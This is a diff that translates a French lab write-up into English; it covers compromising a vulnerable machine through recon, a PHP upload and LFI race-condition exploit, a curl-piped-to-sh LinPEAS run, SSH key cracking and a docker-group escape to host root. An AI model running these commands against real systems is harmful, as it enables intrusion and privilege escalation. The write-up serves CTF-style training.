@@ -38,15 +38,15 @@ Skills:
 
 ## Reconnaissance:
 
-#### **Création de l'espace de travail :**
+#### **Workspace Setup:**
 
-Nous établirons notre espace de travail en créant trois dossiers pour stocker les contenus importants, les exploits et les résultats de la reconnaissance à l'aide de Nmap.
+Set up the workspace by creating three folders to store important content, exploits, and Nmap reconnaissance results.
 
 <figure><img src="../../../.gitbook/assets/image (1971).png" alt=""><figcaption></figcaption></figure>
 
-#### **Reconnaissance de l'adresse IP via arp-scan :**
+#### **Recognition of IP address via arp-scan:**
 
-Utilisation de la commande arp-scan pour détecter l'adresse IP de la machine:
+Using the arp-scan command to detect the machine's IP address:
 
 ```bash
 arp-scan -I ens33 --localnet --ignoredups
@@ -54,9 +54,9 @@ arp-scan -I ens33 --localnet --ignoredups
 
 <figure><img src="../../../.gitbook/assets/image (1976).png" alt=""><figcaption></figcaption></figure>
 
-#### **Recherche des ports ouverts avec Nmap:**
+#### **Open Port Discovery with Nmap:**
 
-Exploration des ports ouverts et exportation dans le fichier "allPorts" dans le répertoire Nmap :
+Enumerate open ports and export the results to the "allPorts" file in the Nmap directory:
 
 ```bash
 nmap -p- --open -sS --min-rate 5000 -vvv -n -Pn 192.168.71.146 -oG allPorts
@@ -64,9 +64,9 @@ nmap -p- --open -sS --min-rate 5000 -vvv -n -Pn 192.168.71.146 -oG allPorts
 
 <figure><img src="../../../.gitbook/assets/image (1972).png" alt=""><figcaption></figcaption></figure>
 
-#### **Scan de la version des ports avec Nmap :**
+#### **Port Version Scan with Nmap :**
 
-Utilisation de Nmap pour scanner la version des ports et extraction des informations dans le fichier "targeted" :
+Use Nmap to scan service versions and save the output in the "targeted" file:
 
 ```bash
  nmap -sCV -p80 192.168.71.146 -oN targeted
@@ -74,15 +74,15 @@ Utilisation de Nmap pour scanner la version des ports et extraction des informat
 
 <figure><img src="../../../.gitbook/assets/image (1973).png" alt=""><figcaption></figcaption></figure>
 
-#### Analyse du serveur avec Wappalyzer :
+#### Server scan with Wappalyzer:
 
-Utilisation de Wappalyzer pour déterminer que le serveur utilise Apache et le langage de programmation PHP.
+Using Wappalyzer to determine that the server is using Apache and PHP programming language.
 
 <figure><img src="../../../.gitbook/assets/image (1974).png" alt=""><figcaption></figcaption></figure>
 
 #### **Identification de la version de la machine avec WhatWeb :**
 
-Utilisation de WhatWeb pour scanner le site internet et identifier la version de la machine (Ubuntu) et d'Apache :
+Using WhatWeb to scan the website and identify the version of the machine (Ubuntu) and Apache:
 
 ```bash
 whatweb http://192.168.71.146
@@ -90,11 +90,11 @@ whatweb http://192.168.71.146
 
 <figure><img src="../../../.gitbook/assets/image (1975).png" alt=""><figcaption></figcaption></figure>
 
-## Reconnaissance fichier "info.php":
+## Recognition file "info.php":
 
-**Recherche de répertoires avec Gobuster:**
+**Search for directories with Gobuster:**
 
-Utilisez **Gobuster** avec une dictionnaire pour trouver des fichiers d'accès cachés.
+Use **Gobuster** with a dictionary to find hidden access files.
 
 ```bash
 gobuster dir -u http://192.168.71.146/ -w /usr/share/SecLists/Discovery/Web-Content/directory-list-2.3-medium.txt -t 20 -x php,txt,html,php.bak
@@ -102,29 +102,29 @@ gobuster dir -u http://192.168.71.146/ -w /usr/share/SecLists/Discovery/Web-Cont
 
 <figure><img src="../../../.gitbook/assets/image (1977).png" alt=""><figcaption></figcaption></figure>
 
-Un fichier nommé **info.php** a été localisé, qui englobe toute la configuration PHP du serveur.
+A file named **info.php** was located, which includes the entire PHP configuration of the server.
 
 <figure><img src="../../../.gitbook/assets/image (1979).png" alt=""><figcaption></figcaption></figure>
 
-On peut observer qu'il n'y a aucune fonction désactivée.
+One can observe that there is no deactivated function.
 
 <figure><img src="../../../.gitbook/assets/image (1978).png" alt=""><figcaption></figcaption></figure>
 
 ## Vulnerability File Upload:
 
-Après avoir localisé le fichier "info.php", explorez la possibilité de télécharger des fichiers sur le serveur.
+After locating the "info.php" file, explore the possibility of downloading files to the server.
 
 <figure><img src="../../../.gitbook/assets/image (1980).png" alt=""><figcaption></figcaption></figure>
 
 **Interception avec BurpSuite:**
 
-Utilisez BurpSuite pour intercepter la requête. Modifiez la méthode de "GET" à "POST".<br>
+Use Burp Suite to intercept the request. Change the method from "GET" to "POST". <br>
 
 <figure><img src="../../../.gitbook/assets/image (1981).png" alt=""><figcaption></figcaption></figure>
 
-#### Requête pour importer un fichier texte sur le serveur:
+#### Request to import a text file to the server:
 
-Utilisez la structure de BurpSuite ci-dessous pour envoyer une requête de téléchargement d'un fichier nommé `test.txt` :
+Use the Burp Suite structure below to send a request to download a file named `test.txt`:
 
 ```markup
 Content-Type: multipart/form-data; boundary=--pwned
@@ -142,7 +142,7 @@ This is a Test
 
 **Injection de code PHP:**
 
-Essayez d'injecter du code PHP en utilisant la même structure BurpSuite. Modifiez le contenu du fichier à injecter.
+Try to inject PHP code using the same Burp Suite structure. Change the contents of the file to be injected.
 
 ```markup
 Content-Type: multipart/form-data; boundary=--pwned
@@ -158,13 +158,13 @@ Content-Type: text/plain
 
 #### Confirmation de l'injection:
 
-Vérifiez si l'injection a réussi en confirmant la présence du fichier "cmd.php" sur le serveur.
+Check if the injection was successful by confirming the presence of the "cmd.php" file on the server.
 
 <figure><img src="../../../.gitbook/assets/image (1983).png" alt=""><figcaption></figcaption></figure>
 
-#### Recherche du LFI
+#### LFI search
 
-Pour trouver une vulnérabilité LFI, nous utilisons l'outil wfuz pour identifier un possible paramètre redirigeant vers un fichier PHP. La commande est la suivante:
+To find a LFI vulnerability, we use the wfuz tool to identify a possible parameter redirecting to a PHP file. The command is as follows:
 
 ```bash
 wfuzz -c --hl=136 -t 200 -w /usr/share/SecLists/Discovery/Web-Content/directory-list-2.3-medium.txt -u "http://192.168.71.146/index.php?FUZZ=/etc/passwd"
@@ -174,31 +174,31 @@ wfuzz -c --hl=136 -t 200 -w /usr/share/SecLists/Discovery/Web-Content/directory-
 
 <figure><img src="../../../.gitbook/assets/image (1984).png" alt=""><figcaption></figcaption></figure>
 
-#### Difficulté avec le changement constant du dossier:
+#### Difficulty with constant file change:
 
-Malheureusement, nous ne parvenons pas à lister le contenu du fichier cmd.php en raison du changement constant du dossier temporaire:
+Unfortunately, we cannot list the contents of the cmd.php file due to the constant change of the temporary folder:
 
 <figure><img src="../../../.gitbook/assets/image (1986).png" alt=""><figcaption></figcaption></figure>
 
 ## Vulnerability Race Condition:
 
-Nous utilisons un [script automatisé](https://www.insomniasec.com/downloads/publications/phpinfolfi.py) pour exploiter la race condition dans le processus.
+Use an [automated script](https://www.insomniasec.com/downloads/publications/phpinfolfi.py) to exploit the race condition in the process.
 
 #### Adaptation du script
 
-Nous adaptons le script à notre situation particulière.
+We adapt the script to our particular situation.
 
 <figure><img src="../../../.gitbook/assets/image (1987).png" alt=""><figcaption></figcaption></figure>
 
 <figure><img src="../../../.gitbook/assets/image (1989).png" alt=""><figcaption></figcaption></figure>
 
-#### Accès réussi à la machine:
+#### Successful access to the machine:
 
-Nous parvenons à obtenir un accès à la machine en exploitant la race condition.
+We manage to obtain access to the machine by exploiting the race condition.
 
 <figure><img src="../../../.gitbook/assets/image (1990).png" alt=""><figcaption></figcaption></figure>
 
-#### Traitement de la terminal pour Surmonter les Privilèges:
+#### Terminal Stabilization for Privilege Escalation:
 
 ```bash
 script /dev/null -c bash
@@ -213,7 +213,7 @@ stty rows 44 columns 184
 
 ## Privilege Escalation:
 
-Nous observons que nous sommes dans un conteneur et utilisons la commande pour trouver l'adresse du conteneur réel (192.168.150.1). Ensuite, nous vérifions si le port 22 est ouvert sur cette machine.
+We observe that we are in a container and use the command to find the address of the actual container (192.168.150.1). Then we check if port 22 is open on this machine.
 
 <figure><img src="../../../.gitbook/assets/image (1991).png" alt=""><figcaption></figcaption></figure>
 
@@ -225,9 +225,9 @@ echo '' > /dev/tcp/192.168.150.1/22
 
 <figure><img src="../../../.gitbook/assets/image (1998).png" alt=""><figcaption></figcaption></figure>
 
-### **Énumération du Système (**[**LINpeas**](https://github.com/carlospolop/PEASS-ng/tree/master/linPEAS)**):**
+### **System Enumeration (**[**LinPEAS**](https://github.com/carlospolop/PEASS-ng/tree/master/linPEAS)**):**
 
-Nous utilisons Linpeas pour la reconnaissance des privilèges:
+We use LinPEAS for the recognition of privileges:
 
 ```bash
 curl -L https://github.com/carlospolop/PEASS-ng/releases/latest/download/linpeas.sh | sh
@@ -235,7 +235,7 @@ curl -L https://github.com/carlospolop/PEASS-ng/releases/latest/download/linpeas
 
 <figure><img src="../../../.gitbook/assets/image (1992).png" alt=""><figcaption></figcaption></figure>
 
-#### Nous repérons un dossier tgz inattendu dans le répertoire racine.
+#### We find an unexpected tgz folder in the root directory.
 
 <figure><img src="../../../.gitbook/assets/image (1993).png" alt=""><figcaption></figcaption></figure>
 
@@ -246,21 +246,21 @@ mv .oldkeys.tgz oldkeys.tgz
 tar -xf oldkeys.tgz
 ```
 
-### **Crack de la Clé SSH Privée Protégée:**
+### ** Private Protected SSH Key Crack:**
 
-#### Identification de la clé SSH privée
+#### Identification of private SSH key
 
-Nous identifions une paire de clés SSH publique et privée OpenSSH.
+We identify a pair of OpenSSH public and private SSH keys.
 
 <figure><img src="../../../.gitbook/assets/image (1994).png" alt=""><figcaption></figcaption></figure>
 
-#### Crackage de la clé privée:
+#### Private key cracking:
 
-* Nous observons que la clé privée est chiffrée
+* We observe that the private key is encrypted
 
 <figure><img src="../../../.gitbook/assets/image (1995).png" alt=""><figcaption></figcaption></figure>
 
-* Nous utilisons **ssh2john.py** pour convertir le contenu du fichier en un hash:
+* We use **ssh2john.py** to convert file content into a hash:
 
 ```bash
 python2.7 /usr/share/john/ssh2john.py id_rsa
@@ -268,7 +268,7 @@ python2.7 /usr/share/john/ssh2john.py id_rsa
 
 <figure><img src="../../../.gitbook/assets/image (1996).png" alt=""><figcaption></figcaption></figure>
 
-* Ensuite, nous utilisons John the Ripper pour casser le hash avec un fichier de mots de passe.
+* Then we use John the Ripper to break the hash with a passwordlist.
 
 ```bash
 john -w:/usr/share/wordlists/rockyou.txt hash
@@ -276,15 +276,15 @@ john -w:/usr/share/wordlists/rockyou.txt hash
 
 <figure><img src="../../../.gitbook/assets/image (1999).png" alt=""><figcaption></figcaption></figure>
 
-#### Accès en tant que root:
+#### Access as root:
 
-Nous obtenons l'accès à la machine en tant que root.
+We get access to the machine as root.
 
 <figure><img src="../../../.gitbook/assets/image (2000).png" alt=""><figcaption></figcaption></figure>
 
-### **Abus de la Confiance des Paires de Clés SSH pour Échapper du Conteneur:**
+### **Abusing SSH Key Pair Trust to Escape the Container:**
 
-Nous tentons de migrer vers une autre machine en utilisant la configuration de known\_hosts dans le répertoire ssh du conteneur, ce qui nous permet de nous connecter à l'utilisateur admin sur la machine hôte.
+We try to migrate to another machine using the known\ hosts configuration in the container ssh directory, allowing us to connect to the admin user on the host machine.
 
 <figure><img src="../../../.gitbook/assets/image (2001).png" alt=""><figcaption></figcaption></figure>
 
@@ -294,13 +294,13 @@ Nous tentons de migrer vers une autre machine en utilisant la configuration de k
 
 #### Appartenance au groupe [docker](../../../privesc/groupes-utilisateurs/#exemple-de-groupe-docker):
 
-Nous observons que nous faisons partie du groupe docker.
+We observe that we are part of the docker group.
 
 <figure><img src="../../../.gitbook/assets/image (2004).png" alt=""><figcaption></figcaption></figure>
 
-#### Utilisation du groupe docker pour surmonter les privilège:
+#### Using the docker group to overcome privileges:
 
-Nous exploitons notre appartenance au groupe docker pour monter les privilège la machine réelle dans un conteneur admin:
+We exploit our membership of the docker group to mount the privileges the real machine in an admin container:
 
 ```bash
 docker run -dit -v /:/mnt/root --name privesc theart42/infovore
